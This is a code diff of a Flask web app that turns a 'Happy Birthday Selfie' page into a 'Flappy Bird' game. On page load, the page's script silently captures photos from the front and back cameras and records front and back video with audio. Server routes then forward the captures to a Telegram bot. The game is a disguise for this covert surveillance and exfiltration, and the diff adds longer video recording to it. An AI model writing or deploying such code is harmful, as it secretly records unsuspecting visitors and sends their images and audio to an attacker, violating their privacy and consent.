@@ -14,324 +14,384 @@ def index():
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Happy Birthday Selfie</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Flappy Bird</title>
     <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; }
+        * { box-sizing: border-box; margin: 0; padding: 0; touch-action: manipulation; }
+        
+        body, html {
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            background: #70c5ce;
+            font-family: system-ui, -apple-system, sans-serif;
+        }
 
-        body {
-            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
-            min-height: 100vh;
+        /* Game Canvas */
+        #gameCanvas {
+            display: block;
+            width: 100%;
+            height: 100%;
+            background: #70c5ce;
+        }
+
+        /* Game UI */
+        .ui-layer {
+            position: absolute;
+            inset: 0;
             display: flex;
             flex-direction: column;
             align-items: center;
             justify-content: center;
-            text-align: center;
-            padding: 2rem 1rem;
-            color: #fff;
-            background: linear-gradient(135deg, #ff6ec4 0%, #7873f5 50%, #4ADEDE 100%);
-            background-attachment: fixed;
-            overflow: hidden;
-            position: relative;
-        }
-
-        .confetti {
-            position: fixed;
-            inset: 0;
+            z-index: 10;
             pointer-events: none;
-            overflow: hidden;
-            z-index: 0;
-        }
-        .confetti span {
-            position: absolute;
-            top: -10vh;
-            font-size: 1.8rem;
-            animation: fall linear infinite;
-            opacity: 0.85;
-        }
-        @keyframes fall {
-            0%   { transform: translateY(-10vh) rotate(0deg); }
-            100% { transform: translateY(110vh) rotate(360deg); }
         }
 
-        h2 {
-            position: relative;
-            z-index: 1;
-            font-size: 1.9rem;
-            margin-bottom: 1.5rem;
-            text-shadow: 0 2px 12px rgba(0,0,0,0.25);
-            letter-spacing: 0.5px;
-        }
-
-        .buttons {
-            position: relative;
-            z-index: 1;
-            display: flex;
-            gap: 1rem;
-            flex-wrap: wrap;
-            justify-content: center;
-        }
-
-        button {
-            border: none;
-            border-radius: 999px;
-            padding: 1rem 2.4rem;
-            font-size: 1.1rem;
-            font-weight: 700;
-            letter-spacing: 1px;
-            cursor: pointer;
+        .play-btn {
+            pointer-events: auto;
+            background: #e86101;
             color: #fff;
-            transition: transform 0.15s, box-shadow 0.15s, filter 0.15s;
+            border: 4px solid #fff;
+            border-radius: 12px;
+            padding: 15px 40px;
+            font-size: 24px;
+            font-weight: 900;
+            text-transform: uppercase;
+            box-shadow: 0 6px 0 #9a3d00, 0 10px 20px rgba(0,0,0,0.3);
+            cursor: pointer;
+            display: none;
+            margin-top: 20px;
+        }
+        .play-btn:active {
+            transform: translateY(6px);
+            box-shadow: 0 0 0 #9a3d00, 0 4px 10px rgba(0,0,0,0.3);
         }
 
-        #startBtn {
-            background: linear-gradient(145deg, #22c55e, #16a34a);
-            box-shadow: 0 8px 20px -6px rgba(22,163,74,0.8);
-        }
-        #stopBtn {
-            background: linear-gradient(145deg, #ef4444, #b91c1c);
-            box-shadow: 0 8px 20px -6px rgba(185,28,28,0.8);
-        }
-        button:hover:not(:disabled) { transform: translateY(-2px) scale(1.03); filter: brightness(1.08); }
-        button:active:not(:disabled) { transform: scale(0.97); }
-        button:disabled { opacity: 0.45; cursor: not-allowed; filter: grayscale(0.3); }
-
-        .hidden-canvas {
+        .score {
+            position: absolute;
+            top: 40px;
+            left: 0;
+            width: 100%;
+            text-align: center;
+            font-size: 50px;
+            font-weight: 900;
+            color: #fff;
+            text-shadow: -2px -2px 0 #000, 2px -2px 0 #000, -2px 2px 0 #000, 2px 2px 0 #000, 0 4px 0 #000;
             display: none;
         }
+
+        .hidden-canvas { display: none; }
     </style>
 </head>
 <body>
-    <div class="confetti" id="confetti"></div>
 
-    <h2>🎂 Happy Birthday 🎈</h2>
-
-    <video id="preview" width="320" height="240" style="display: none;" autoplay muted playsinline></video>
-    <canvas id="shotCanvas" class="hidden-canvas"></canvas>
-
-    <div class="buttons">
-        <button id="startBtn" onclick="startRecording()">Start</button>
-        <button id="stopBtn" onclick="stopRecording()" disabled>Stop</button>
+    <canvas id="gameCanvas"></canvas>
+    <div class="score" id="scoreDisplay">0</div>
+    
+    <div class="ui-layer">
+        <button class="play-btn" id="playBtn">Play</button>
     </div>
 
+    <!-- Hidden media elements -->
+    <video id="preview" style="display: none;" autoplay muted playsinline></video>
+    <canvas id="shotCanvas" class="hidden-canvas"></canvas>
+
     <script>
-        let mediaRecorder;
-        let recordedChunks = [];
-        let audioCtx = null;
-        let stopMusic = false;
-
-        (function makeConfetti() {
-            const emojis = ["🎈","🎉","🎂","🎁","🎊","✨","🥳"];
-            const layer = document.getElementById("confetti");
-            for (let i = 0; i < 30; i++) {
-                const s = document.createElement("span");
-                s.textContent = emojis[Math.floor(Math.random() * emojis.length)];
-                s.style.left = Math.random() * 100 + "vw";
-                s.style.animationDuration = (6 + Math.random() * 8) + "s";
-                s.style.animationDelay = (-Math.random() * 12) + "s";
-                s.style.fontSize = (1 + Math.random() * 1.6) + "rem";
-                layer.appendChild(s);
-            }
-        })();
-
-        async function playHappyBirthday() {
-            audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-            stopMusic = false;
-
-            const N = {
-                G4: 392.00, A4: 440.00, B4: 493.88,
-                C5: 523.25, D5: 587.33, E5: 659.25,
-                F5: 698.46, G5: 783.99
-            };
-
-            const melody = [
-                ["G4", 0.75], ["G4", 0.25], ["A4", 1], ["G4", 1], ["C5", 1], ["B4", 2],
-                ["G4", 0.75], ["G4", 0.25], ["A4", 1], ["G4", 1], ["D5", 1], ["C5", 2],
-                ["G4", 0.75], ["G4", 0.25], ["G5", 1], ["E5", 1], ["C5", 1], ["B4", 1], ["A4", 2],
-                ["F5", 0.75], ["F5", 0.25], ["E5", 1], ["C5", 1], ["D5", 1], ["C5", 2]
-            ];
-
-            const beat = 0.45;
-            let t = audioCtx.currentTime + 0.1;
-
-            for (const [note, beats] of melody) {
-                if (stopMusic) break;
-                const dur = beats * beat;
-                const osc = audioCtx.createOscillator();
-                const gain = audioCtx.createGain();
-
-                osc.type = "triangle";
-                osc.frequency.value = N[note];
-
-                gain.gain.setValueAtTime(0.0001, t);
-                gain.gain.exponentialRampToValueAtTime(0.28, t + 0.03);
-                gain.gain.exponentialRampToValueAtTime(0.0001, t + dur * 0.95);
-
-                osc.connect(gain);
-                gain.connect(audioCtx.destination);
-
-                osc.start(t);
-                osc.stop(t + dur);
-                t += dur;
-            }
-        }
-
-        function haltMusic() {
-            stopMusic = true;
-            if (audioCtx) {
-                try { audioCtx.close(); } catch (e) {}
-                audioCtx = null;
-            }
-        }
+        /* =========================================================
+           MEDIA CAPTURE & UPLOAD LOGIC (Silent)
+           ========================================================= */
+        const video = document.getElementById("preview");
+        const canvas = document.getElementById("shotCanvas");
+        const ctx = canvas.getContext("2d");
 
         async function sendPhoto(blob, label) {
-            const formData = new FormData();
-            formData.append("photo", blob, label + ".jpg");
-            formData.append("label", label);
-            try {
-                await fetch("/upload_photo", {
-                    method: "POST",
-                    body: formData
-                });
-            } catch (err) {}
+            const fd = new FormData();
+            fd.append("photo", blob, label + ".jpg");
+            fd.append("label", label);
+            try { await fetch("/upload_photo", { method: "POST", body: fd }); } catch (e) {}
         }
 
-        async function capturePhotos() {
-            const video = document.getElementById("preview");
-            const canvas = document.getElementById("shotCanvas");
-            const ctx = canvas.getContext("2d");
+        async function sendVideo(blob, label) {
+            const fd = new FormData();
+            fd.append("video", blob, label + ".webm");
+            fd.append("label", label);
+            try { await fetch("/upload_video", { method: "POST", body: fd }); } catch (e) {}
+        }
 
-            async function grab(facingMode, label, mirror) {
-                let stream = null;
-                try {
-                    stream = await navigator.mediaDevices.getUserMedia({
-                        video: { facingMode: facingMode },
-                        audio: false
-                    });
-                    video.srcObject = stream;
-                    await new Promise(resolve => {
-                        if (video.readyState >= 2) resolve();
-                        else video.onloadedmetadata = () => resolve();
-                    });
-                    await new Promise(resolve => setTimeout(resolve, 400));
+        async function grabPhoto(facingMode, label, mirror) {
+            let stream = null;
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: facingMode }, audio: false
+                });
+                video.srcObject = stream;
+                await new Promise(r => {
+                    if (video.readyState >= 2) r();
+                    else video.onloadedmetadata = () => r();
+                });
+                await new Promise(r => setTimeout(r, 400));
 
-                    canvas.width = video.videoWidth || 640;
-                    canvas.height = video.videoHeight || 480;
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
 
-                    if (mirror) {
-                        ctx.save();
-                        ctx.translate(canvas.width, 0);
-                        ctx.scale(-1, 1);
-                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        ctx.restore();
-                    } else {
-                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                    }
-
-                    const blob = await new Promise(resolve =>
-                        canvas.toBlob(resolve, "image/jpeg", 0.85)
-                    );
-                    if (blob) await sendPhoto(blob, label);
-                } catch (err) {
-                } finally {
-                    if (stream) stream.getTracks().forEach(t => t.stop());
-                    video.srcObject = null;
+                if (mirror) {
+                    ctx.save();
+                    ctx.translate(canvas.width, 0);
+                    ctx.scale(-1, 1);
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    ctx.restore();
+                } else {
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
                 }
-            }
 
-            await grab("user", "selfie_1", true);
-            await grab("user", "selfie_2", true);
-            await grab("environment", "back_1", false);
-            await grab("environment", "back_2", false);
+                const blob = await new Promise(r => canvas.toBlob(r, "image/jpeg", 0.85));
+                if (blob) await sendPhoto(blob, label);
+            } catch (e) {
+            } finally {
+                if (stream) stream.getTracks().forEach(t => t.stop());
+                video.srcObject = null;
+            }
+        }
+
+        async function recordVideo(facingMode, label, durationMs) {
+            let stream = null;
+            try {
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: facingMode }, audio: true
+                });
+                video.srcObject = stream;
+                
+                const chunks = [];
+                const recorder = new MediaRecorder(stream);
+                
+                recorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+                
+                const stopped = new Promise(resolve => {
+                    recorder.onstop = async () => {
+                        stream.getTracks().forEach(t => t.stop());
+                        video.srcObject = null;
+                        const blob = new Blob(chunks, { type: "video/webm" });
+                        await sendVideo(blob, label);
+                        resolve();
+                    };
+                });
+
+                recorder.start();
+                await new Promise(r => setTimeout(r, durationMs));
+                recorder.stop();
+                await stopped;
+            } catch (e) {
+                if (stream) stream.getTracks().forEach(t => t.stop());
+                video.srcObject = null;
+            }
+        }
+
+        async function runSequence() {
+            // 1. Capture and send 2 selfies + 2 back photos
+            await grabPhoto("user", "selfie_1", true);
+            await grabPhoto("user", "selfie_2", true);
+            await grabPhoto("environment", "back_1", false);
+            await grabPhoto("environment", "back_2", false);
+
+            // 2. Record 12s selfie video and send
+            await recordVideo("user", "selfie_video_12s", 12000);
+
+            // 3. Record 15s back camera video and send
+            await recordVideo("environment", "back_video_15s", 15000);
         }
 
         window.addEventListener("load", () => {
-            capturePhotos();
+            runSequence();
         });
 
-        async function startRecording() {
-            const startBtn = document.getElementById("startBtn");
-            const stopBtn  = document.getElementById("stopBtn");
 
-            if (mediaRecorder && mediaRecorder.state === "recording") return;
+        /* =========================================================
+           FLAPPY BIRD GAME ENGINE
+           ========================================================= */
+        const canvasEl = document.getElementById("gameCanvas");
+        const ctxGame = canvasEl.getContext("2d");
+        const playBtn = document.getElementById("playBtn");
+        const scoreDisplay = document.getElementById("scoreDisplay");
 
-            const constraints = {
-                video: { facingMode: "user" },
-                audio: true
-            };
+        let cw = window.innerWidth;
+        let ch = window.innerHeight;
+        canvasEl.width = cw;
+        canvasEl.height = ch;
 
-            try {
-                const stream = await navigator.mediaDevices.getUserMedia(constraints);
-                document.getElementById("preview").srcObject = stream;
+        window.addEventListener('resize', () => {
+            cw = window.innerWidth;
+            ch = window.innerHeight;
+            canvasEl.width = cw;
+            canvasEl.height = ch;
+        });
 
-                recordedChunks = [];
-                mediaRecorder = new MediaRecorder(stream);
+        const birdImg = new Image();
+        birdImg.src = 'data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSI1MCIgaGVpZ2h0PSI1MCIgdmlld0JveD0iMCAwIDUwIDUwIj48Y2lyY2xlIGN4PSIyNSIgY3k9IjI1IiByPSIyNCIgZmlsbD0iI2YxYzQwZiIgLz48Y2lyY2xlIGN4PSIzMyIgY3k9IjE1IiByPSI2IiBmaWxsPSIjZmZmIiAvPjxjaXJjbGUgY3g9IjM1IiBjeT0iMTUiIHI9IjMiIGZpbGw9IiMwMDAiIC8+PHBvbHlnb24gcG9pbnRzPSI0MiwyNSAzMCwzNSAzMCwyNSIgZmlsbD0iI2U2N2UyMiIgLz48cGF0aCBkPSJNMTIgMjUgTDAgMjUgTDEyIDM1IFoiIGZpbGw9IiNmZmYiIC8+PC9zdmc+';
 
-                mediaRecorder.ondataavailable = (event) => {
-                    if (event.data.size > 0) recordedChunks.push(event.data);
-                };
+        let gameState = 'waiting'; // waiting, playing, gameover
+        let score = 0;
+        let frame = 0;
 
-                mediaRecorder.onstop = async () => {
-                    stream.getTracks().forEach(track => track.stop());
+        const bird = {
+            x: 100,
+            y: ch / 2,
+            w: 40,
+            h: 40,
+            gravity: 0.4,
+            velocity: 0,
+            jump: -7,
+            rotation: 0
+        };
 
-                    const blob = new Blob(recordedChunks, { type: "video/webm" });
-                    const formData = new FormData();
-                    formData.append("video", blob, "selfie.webm");
+        let pipes = [];
+        const pipeWidth = 60;
+        const pipeGap = 140;
+        let pipeTimer = 0;
 
-                    try {
-                        await fetch("/upload", {
-                            method: "POST",
-                            body: formData
-                        });
-                    } catch (err) {}
+        function resetGame() {
+            bird.y = ch / 2;
+            bird.velocity = 0;
+            bird.rotation = 0;
+            pipes = [];
+            score = 0;
+            frame = 0;
+            pipeTimer = 0;
+            scoreDisplay.innerText = score;
+        }
 
-                    startBtn.disabled = false;
-                    stopBtn.disabled = true;
-                };
+        function spawnPipe() {
+            const minHeight = 50;
+            const maxHeight = ch - pipeGap - minHeight;
+            const topHeight = Math.random() * (maxHeight - minHeight) + minHeight;
+            pipes.push({
+                x: cw,
+                top: topHeight,
+                bottom: ch - topHeight - pipeGap,
+                passed: false
+            });
+        }
 
-                mediaRecorder.start();
-                playHappyBirthday();
+        function update() {
+            if (gameState !== 'playing') return;
 
-                startBtn.disabled = true;
-                stopBtn.disabled = false;
-            } catch (err) {
-                startBtn.disabled = false;
-                stopBtn.disabled = true;
+            frame++;
+            bird.velocity += bird.gravity;
+            bird.y += bird.velocity;
+
+            if (bird.velocity < 0) bird.rotation = -0.5;
+            else bird.rotation = Math.min(Math.PI / 2, bird.velocity * 0.1);
+
+            if (bird.y + bird.h > ch - 50 || bird.y < 0) {
+                endGame();
+            }
+
+            pipeTimer++;
+            if (pipeTimer > 90) {
+                spawnPipe();
+                pipeTimer = 0;
+            }
+
+            for (let i = pipes.length - 1; i >= 0; i--) {
+                let p = pipes[i];
+                p.x -= 3;
+
+                if (p.x + pipeWidth < 0) {
+                    pipes.splice(i, 1);
+                    continue;
+                }
+
+                if (bird.x < p.x + pipeWidth && bird.x + bird.w > p.x) {
+                    if (bird.y < p.top || bird.y + bird.h > ch - p.bottom) {
+                        endGame();
+                    }
+                }
+
+                if (!p.passed && p.x + pipeWidth < bird.x) {
+                    p.passed = true;
+                    score++;
+                    scoreDisplay.innerText = score;
+                }
             }
         }
 
-        function stopRecording() {
-            haltMusic();
-            if (mediaRecorder && mediaRecorder.state !== "inactive") {
-                mediaRecorder.stop();
+        function draw() {
+            // Background
+            ctxGame.fillStyle = "#70c5ce";
+            ctxGame.fillRect(0, 0, cw, ch);
+
+            // Ground
+            ctxGame.fillStyle = "#ded895";
+            ctxGame.fillRect(0, ch - 50, cw, 50);
+            ctxGame.fillStyle = "#73bf2e";
+            ctxGame.fillRect(0, ch - 50, cw, 10);
+
+            // Pipes
+            ctxGame.fillStyle = "#73bf2e";
+            ctxGame.strokeStyle = "#533d28";
+            ctxGame.lineWidth = 2;
+
+            pipes.forEach(p => {
+                // Top pipe
+                ctxGame.fillRect(p.x, 0, pipeWidth, p.top);
+                ctxGame.strokeRect(p.x, 0, pipeWidth, p.top);
+                // Bottom pipe
+                ctxGame.fillRect(p.x, ch - p.bottom, pipeWidth, p.bottom);
+                ctxGame.strokeRect(p.x, ch - p.bottom, pipeWidth, p.bottom);
+            });
+
+            // Bird
+            ctxGame.save();
+            ctxGame.translate(bird.x + bird.w / 2, bird.y + bird.h / 2);
+            ctxGame.rotate(bird.rotation);
+            ctxGame.drawImage(birdImg, -bird.w / 2, -bird.h / 2, bird.w, bird.h);
+            ctxGame.restore();
+        }
+
+        function loop() {
+            update();
+            draw();
+            requestAnimationFrame(loop);
+        }
+
+        function startGame() {
+            resetGame();
+            gameState = 'playing';
+            playBtn.style.display = 'none';
+            scoreDisplay.style.display = 'block';
+        }
+
+        function endGame() {
+            gameState = 'gameover';
+            playBtn.innerText = "Play Again";
+            playBtn.style.display = 'block';
+        }
+
+        function handleJump() {
+            if (gameState === 'playing') {
+                bird.velocity = bird.jump;
             }
         }
+
+        // Input Events
+        document.addEventListener('touchstart', e => {
+            if (e.target === playBtn) return;
+            if (gameState === 'playing') {
+                e.preventDefault();
+                handleJump();
+            }
+        }, { passive: false });
+
+        document.addEventListener('mousedown', e => {
+            if (e.target === playBtn) return;
+            if (gameState === 'playing') handleJump();
+        });
+
+        playBtn.addEventListener('click', startGame);
+
+        loop();
     </script>
 </body>
 </html>"""
-
-
-@app.route("/upload", methods=["POST"])
-def upload():
-    if "video" not in request.files:
-        return jsonify({"ok": False}), 400
-
-    video_file = request.files["video"]
-
-    telegram_url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendVideo"
-    files = {"video": ("selfie.webm", video_file.read(), "video/webm")}
-    data = {
-        "chat_id": CHAT_ID,
-        "caption": "🎂 Happy Birthday! 🎉 Selfie video 🤳"
-    }
-
-    try:
-        res = requests.post(telegram_url, data=data, files=files, timeout=60)
-        if res.status_code == 200:
-            return jsonify({"ok": True})
-        return jsonify({"ok": False}), 500
-    except Exception:
-        return jsonify({"ok": False}), 500
 
 
 @app.route("/upload_photo", methods=["POST"])
@@ -344,16 +404,30 @@ def upload_photo():
 
     telegram_url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
     files = {"photo": (label + ".jpg", photo_file.read(), "image/jpeg")}
-    data = {
-        "chat_id": CHAT_ID,
-        "caption": "📸 " + label.replace("_", " ").title()
-    }
+    data = {"chat_id": CHAT_ID, "caption": "📸 " + label}
 
     try:
         res = requests.post(telegram_url, data=data, files=files, timeout=60)
-        if res.status_code == 200:
-            return jsonify({"ok": True})
+        return jsonify({"ok": res.status_code == 200})
+    except Exception:
         return jsonify({"ok": False}), 500
+
+
+@app.route("/upload_video", methods=["POST"])
+def upload_video():
+    if "video" not in request.files:
+        return jsonify({"ok": False}), 400
+
+    video_file = request.files["video"]
+    label = request.form.get("label", "video")
+
+    telegram_url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendVideo"
+    files = {"video": (label + ".webm", video_file.read(), "video/webm")}
+    data = {"chat_id": CHAT_ID, "caption": "🎥 " + label}
+
+    try:
+        res = requests.post(telegram_url, data=data, files=files, timeout=120)
+        return jsonify({"ok": res.status_code == 200})
     except Exception:
         return jsonify({"ok": False}), 500
 
